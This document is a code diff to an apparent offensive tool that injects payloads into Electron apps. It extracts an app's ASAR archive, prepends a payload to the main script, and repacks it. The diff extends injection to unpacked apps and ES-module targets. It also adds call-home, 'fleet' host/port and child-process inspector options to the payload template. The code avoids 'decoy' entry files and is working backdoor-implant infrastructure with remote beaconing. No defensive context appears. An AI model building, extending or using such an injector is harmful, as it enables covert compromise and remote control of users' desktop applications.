@@ -1,6 +1,6 @@
-import { join, basename } from 'path'
+import { join, basename, dirname } from 'path'
 import { promises as fs } from 'fs'
-import { existsSync } from 'fs'
+import { existsSync, statSync } from 'fs'
 import { createHash, randomBytes } from 'crypto'
 import { tmpdir } from 'os'
 import { extractAll, createPackage, uncache } from '@electron/asar'
@@ -87,7 +87,7 @@ async function findJavaScriptFiles(dir, relativePath = '') {
         }
         const subDirFiles = await findJavaScriptFiles(fullPath, relativeFilePath)
         jsFiles.push(...subDirFiles)
-      } else if (entry.name.endsWith('.js')) {
+      } else if (entry.name.endsWith('.js') || entry.name.endsWith('.cjs')) {
         jsFiles.push(relativeFilePath)
       }
     }
@@ -98,49 +98,73 @@ async function findJavaScriptFiles(dir, relativePath = '') {
   return jsFiles
 }
 
+// Is the injection target an ES module? (.mjs, or a non-.cjs file in a
+// "type":"module" package.) The hook is CommonJS, so ESM targets get a small
+// shim prepended that makes require() available; see ESM_REQUIRE_SHIM.
+function isEsmTarget(pkg, relPath) {
+  if (relPath.endsWith('.mjs')) return true
+  if (relPath.endsWith('.cjs')) return false
+  return !!(pkg && pkg.type === 'module')
+}
+
+// Prepended to an ESM entry so the CommonJS hook's bare require() resolves.
+const ESM_REQUIRE_SHIM =
+  "import { createRequire as __spektrosCreateRequire } from 'node:module';\n" +
+  'globalThis.require = globalThis.require || __spektrosCreateRequire(import.meta.url);\n'
+
+async function readPackageJson(extractDir) {
+  const packagePath = join(extractDir, 'package.json')
+  if (!existsSync(packagePath)) return null
+  try {
+    return JSON.parse(await fs.readFile(packagePath, 'utf8'))
+  } catch (error) {
+    console.warn('Failed to parse package.json:', error.message)
+    return null
+  }
+}
+
 async function findMainScript(extractDir) {
+  const pkg = await readPackageJson(extractDir)
+
+  // package.json "main" is the authoritative Electron entry point; prefer it
+  // over guessing by filename, so we never inject into a decoy index.js/app.js.
+  if (pkg && pkg.main) {
+    const mainPath = join(extractDir, pkg.main)
+    if (existsSync(mainPath)) {
+      console.log(`✅ Found main script from package.json: ${pkg.main}`)
+      return pkg.main
+    }
+    console.warn(`package.json "main" (${pkg.main}) is not present in the archive; falling back`)
+  }
+
   const commonMainFiles = [
     'main.js',
     'index.js',
     'app.js',
     'electron.js',
+    'main.cjs',
+    'index.cjs',
     'main.bundle.js',
     'main.bundle.cjs',
     'dist/main/index.js',
     'src/main/index.js'
   ]
-
   for (const file of commonMainFiles) {
-    const filePath = join(extractDir, file)
-    if (existsSync(filePath)) {
+    if (existsSync(join(extractDir, file))) {
       console.log(`✅ Found main script: ${file}`)
       return file
     }
   }
 
-  const packagePath = join(extractDir, 'package.json')
-  if (existsSync(packagePath)) {
-    try {
-      const packageData = JSON.parse(await fs.readFile(packagePath, 'utf8'))
-      if (packageData.main) {
-        const mainPath = join(extractDir, packageData.main)
-        if (existsSync(mainPath)) {
-          console.log(`✅ Found main script from package.json: ${packageData.main}`)
-          return packageData.main
-        }
-      }
-    } catch (error) {
-      console.warn('Failed to parse package.json:', error.message)
-    }
-  }
-
   const jsFiles = await findJavaScriptFiles(extractDir)
   if (jsFiles.length > 0) {
-    console.log(`✅ Found JavaScript file: ${jsFiles[0]}`)
+    console.log(`✅ Found JavaScript file (last resort): ${jsFiles[0]}`)
     return jsFiles[0]
   }
 
-  throw new Error('No suitable script found in ASAR')
+  throw new Error(
+    'No suitable main script found in ASAR (checked package.json main, common names, and a file scan)'
+  )
 }
 
 async function injectPayloadIntoScript(scriptPath, payload) {
@@ -191,20 +215,30 @@ export function createInjector({ payloadsPath, backupsPath }) {
 
   // Core injection step shared by every entry point: extract, prepend the
   // payload to the target script, back up the original ASAR, then repack.
-  async function injectContent(payloadContent, asarPath, customTarget = null) {
+  async function injectContent(payloadContent, targetPath, customTarget = null) {
+    if (!targetPath || !existsSync(targetPath)) {
+      throw new Error(`Injection target not found: ${targetPath}`)
+    }
+    if (!payloadContent || !payloadContent.trim()) {
+      throw new Error('Payload content is empty')
+    }
+
+    // Unpacked apps (a directory with no app.asar, or a bare main script) are
+    // injected directly on disk with no extract/repack.
+    const stat = statSync(targetPath)
+    if (stat.isDirectory()) {
+      return injectUnpacked(payloadContent, targetPath, customTarget)
+    }
+    if (!targetPath.endsWith('.asar')) {
+      return injectUnpacked(payloadContent, dirname(targetPath), basename(targetPath))
+    }
+
     let extractDir = null
-
     try {
-      if (!asarPath || !existsSync(asarPath)) {
-        throw new Error(`ASAR file not found: ${asarPath}`)
-      }
-      if (!payloadContent || !payloadContent.trim()) {
-        throw new Error('Payload content is empty')
-      }
-
-      extractDir = await extractAsar(asarPath)
+      extractDir = await extractAsar(targetPath)
       console.log(`📂 Extracted ASAR to: ${extractDir}`)
 
+      const pkg = await readPackageJson(extractDir)
       let mainScript
       if (customTarget) {
         mainScript = customTarget
@@ -214,18 +248,24 @@ export function createInjector({ payloadsPath, backupsPath }) {
         console.log(`🎯 Found main script: ${mainScript}`)
       }
 
+      const esm = isEsmTarget(pkg, mainScript)
+      const content = esm ? ESM_REQUIRE_SHIM + '\n' + payloadContent : payloadContent
+
       const scriptPath = join(extractDir, mainScript)
-      await injectPayloadIntoScript(scriptPath, payloadContent)
-      console.log(`💉 Injected payload into: ${mainScript}`)
+      await injectPayloadIntoScript(scriptPath, content)
+      console.log(`💉 Injected payload into: ${mainScript}${esm ? ' (ESM shim added)' : ''}`)
 
-      const backupPath = await createBackup(asarPath)
+      const backupPath = await createBackup(targetPath)
 
-      await repackAsar(extractDir, asarPath)
-      console.log(`📦 Repacked ASAR: ${asarPath}`)
+      await repackAsar(extractDir, targetPath)
+      console.log(`📦 Repacked ASAR: ${targetPath}`)
 
       return {
         success: true,
+        mode: 'asar',
         injectedFile: mainScript,
+        injectedPath: targetPath,
+        esm,
         backupPath,
         message: 'Payload injected successfully'
       }
@@ -240,6 +280,36 @@ export function createInjector({ payloadsPath, backupsPath }) {
           console.warn(`Warning: Could not cleanup temp directory: ${extractDir}`)
         }
       }
+    }
+  }
+
+  // Inject into an unpacked app: prepend the payload to its main script on disk,
+  // backing up just that file. No asar involved.
+  async function injectUnpacked(payloadContent, appRoot, customTarget = null) {
+    const pkg = await readPackageJson(appRoot)
+    const mainScript = customTarget || (await findMainScript(appRoot))
+    const scriptPath = join(appRoot, mainScript)
+    if (!existsSync(scriptPath)) {
+      throw new Error(`Main script not found in unpacked app: ${mainScript}`)
+    }
+
+    const esm = isEsmTarget(pkg, mainScript)
+    const content = esm ? ESM_REQUIRE_SHIM + '\n' + payloadContent : payloadContent
+
+    // Back up the entry file itself, keyed by its own path, so restoreBackup
+    // validates and restores it exactly as it does for an asar.
+    const backupPath = await createBackup(scriptPath)
+    await injectPayloadIntoScript(scriptPath, content)
+    console.log(`💉 Injected into unpacked app: ${mainScript}${esm ? ' (ESM shim added)' : ''}`)
+
+    return {
+      success: true,
+      mode: 'unpacked',
+      injectedFile: mainScript,
+      injectedPath: scriptPath,
+      esm,
+      backupPath,
+      message: 'Payload injected into unpacked app successfully'
     }
   }
 
@@ -265,6 +335,11 @@ export function createInjector({ payloadsPath, backupsPath }) {
       callHomeInterval = 60000,
       jobTimeout = 10000,
       enableCallHome = true,
+      enableFleet = false,
+      fleetHost = callHomeHost,
+      fleetPort = callHomePort,
+      inspectChildren = false,
+      inspectBase = 9500,
       customTarget = null
     } = config
 
@@ -281,7 +356,12 @@ export function createInjector({ payloadsPath, backupsPath }) {
       CALL_HOME_PORT: callHomePort,
       CALL_HOME_INTERVAL: callHomeInterval,
       JOB_TIMEOUT: jobTimeout,
-      ENABLE_CALL_HOME: enableCallHome ? 'true' : 'false'
+      ENABLE_CALL_HOME: enableCallHome ? 'true' : 'false',
+      ENABLE_FLEET: enableFleet ? 'true' : 'false',
+      FLEET_HOST: fleetHost,
+      FLEET_PORT: fleetPort,
+      INSPECT_CHILDREN: inspectChildren ? 'true' : 'false',
+      INSPECT_BASE: inspectBase
     }
 
     const code = templatePayload(hook.code, templateVars)
